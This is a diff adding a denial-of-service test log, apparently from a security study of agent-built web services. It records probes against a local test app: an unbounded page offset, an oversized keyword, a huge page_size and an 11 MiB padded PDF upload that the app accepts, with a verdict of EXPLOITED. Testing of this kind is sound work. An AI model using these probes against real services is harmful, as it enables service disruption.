@@ -1,0 +1,85 @@
+attack: A-DOS (V4/CWE-770)
+target: naive http://localhost:3001
+run: 2026-12-03T19:33:15.391Z id 4a5518
+expected: EXPLOITED
+observed: search 200, deep page 200, page_size 400, long keyword 400, 11MiB upload 201
+verdict: EXPLOITED
+note: ms/bytes: search 3/407, deep page 3/53, upload 188 ms; deep offset accepted: true; 11 MiB stored: true
+
+--- probe: leading-wildcard keyword search ---
+REQUEST  GET http://localhost:3001/api/v1/projects?keyword=a&page_size=100
+  Authorization: Bearer eyJhbG...tNs3AA
+  body: (none)
+RESPONSE 200 (3 ms, 407 bytes)
+  content-type: application/json; charset=utf-8
+  content-length: 407
+  x-powered-by: Express
+  body: {"items":[{"id":"e42d1eef-1d49-4968-a9a9-8dfa2a644559","title":"AI-Agent Secure Pipeline Study","description":"Measures how secure-by-design prompting changes vulnerabilities in agent-generated services.","created_at":"2026-12-03T15:34:07.442Z","updated_at":"2026-12-03T15:34:07.442Z","revision_version":1,"artifact_counts":{"manuscripts":0,"videos":0,"repositories":0}}],"page":1,"page_size":100,"total":1}
+
+--- probe: huge offset (page=1000000) ---
+REQUEST  GET http://localhost:3001/api/v1/projects?keyword=a&page=1000000&page_size=100
+  Authorization: Bearer eyJhbG...tNs3AA
+  body: (none)
+RESPONSE 200 (3 ms, 53 bytes)
+  content-type: application/json; charset=utf-8
+  content-length: 53
+  x-powered-by: Express
+  body: {"items":[],"page":1000000,"page_size":100,"total":1}
+
+--- probe: huge page_size ---
+REQUEST  GET http://localhost:3001/api/v1/projects?page_size=1000000
+  Authorization: Bearer eyJhbG...tNs3AA
+  body: (none)
+RESPONSE 400 (1 ms, 155 bytes)
+  content-type: application/json; charset=utf-8
+  content-length: 155
+  x-powered-by: Express
+  body: {"error":{"code":"validation_error","message":"page_size must be an integer between 1 and 100","details":[{"field":"page_size","message":"out of range"}]}}
+
+--- probe: 5000-character keyword ---
+REQUEST  GET http://localhost:3001/api/v1/projects?keyword=aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+...[trimmed, 5046 chars total]...
+aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+  Authorization: Bearer eyJhbG...tNs3AA
+  body: (none)
+RESPONSE 400 (1 ms, 143 bytes)
+  content-type: application/json; charset=utf-8
+  content-length: 143
+  x-powered-by: Express
+  body: {"error":{"code":"validation_error","message":"keyword is too long (max 200 characters)","details":[{"field":"keyword","message":"too long"}]}}
+
+--- setup: alice creates a fixture project ---
+REQUEST  POST http://localhost:3001/api/v1/projects
+  Authorization: Bearer eyJhbG...tNs3AA
+  Content-Type: application/json
+  Content-Length: 171
+  body: {"title":"PA4 fixture dos 4a5518","description":"PA4 DAST fixture","members":[{"name":"Mia Chen","email":"mchen@pp.example.edu","role":"student"}],"unit_ids":["lab-sail"]}
+RESPONSE 201 (4 ms, 538 bytes)
+  content-type: application/json; charset=utf-8
+  content-length: 538
+  x-powered-by: Express
+  body: {"id":"4f3b6179-5275-427f-b821-38bb059d6a9e","title":"PA4 fixture dos 4a5518","description":"PA4 DAST fixture","created_at":"2026-12-03T19:33:15.167Z","updated_at":"2026-12-03T19:33:15.167Z","revision_version":1,"artifact_counts":{"manuscripts":0,"videos":0,"repositories":0},"members":[{"id":"da25cee3-1171-4857-b1b4-745487177113","name":"Mia Chen","email":"mchen@pp.example.edu","role":"student"}],"academic_units":[{"id":"lab-sail","unit_type":"lab","code":null,"name":"Secure AI Lab","department":"CS","term":null,"program_id":null}]}
+
+--- setup: alice adds a manuscript record ---
+REQUEST  POST http://localhost:3001/api/v1/projects/4f3b6179-5275-427f-b821-38bb059d6a9e/artifacts/manuscripts
+  Authorization: Bearer eyJhbG...tNs3AA
+  Content-Type: application/json
+  Content-Length: 33
+  body: {"title":"PA4 manuscript 4a5518"}
+RESPONSE 201 (3 ms, 394 bytes)
+  content-type: application/json; charset=utf-8
+  content-length: 394
+  x-powered-by: Express
+  body: {"id":"85c4f9d7-cc41-4ca1-a423-075629ba3412","project_id":"4f3b6179-5275-427f-b821-38bb059d6a9e","artifact_type":"manuscripts","created_at":"2026-12-03T19:33:15.171Z","updated_at":"2026-12-03T19:33:15.171Z","title":"PA4 manuscript 4a5518","abstract":"","authors":[],"keywords":[],"year":null,"publisher":null,"has_file":false,"original_file_name":null,"file_size_bytes":null,"file_sha256":null}
+
+--- probe: 11 MiB upload ---
+REQUEST  POST http://localhost:3001/api/v1/projects/4f3b6179-5275-427f-b821-38bb059d6a9e/artifacts/manuscripts/85c4f9d7-cc41-4ca1-a423-075629ba3412/file
+  Authorization: Bearer eyJhbG...tNs3AA
+  Content-Type: multipart/form-data
+  body: form field "file": filename="big.pdf", 11534345 bytes, sha256 00c22f810509746a8a92d1f49873fb3dcecec94bfff23ca93dc01646b198465a
+first bytes: "%PDF-1.4\nAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA"
+RESPONSE 201 (188 ms, 464 bytes)
+  content-type: application/json; charset=utf-8
+  content-length: 464
+  x-powered-by: Express
+  body: {"id":"85c4f9d7-cc41-4ca1-a423-075629ba3412","project_id":"4f3b6179-5275-427f-b821-38bb059d6a9e","artifact_type":"manuscripts","created_at":"2026-12-03T19:33:15.171Z","updated_at":"2026-12-03T19:33:15.382Z","title":"PA4 manuscript 4a5518","abstract":"","authors":[],"keywords":[],"year":null,"publisher":null,"has_file":true,"original_file_name":"big.pdf","file_size_bytes":11534345,"file_sha256":"00c22f810509746a8a92d1f49873fb3dcecec94bfff23ca93dc01646b198465a"}
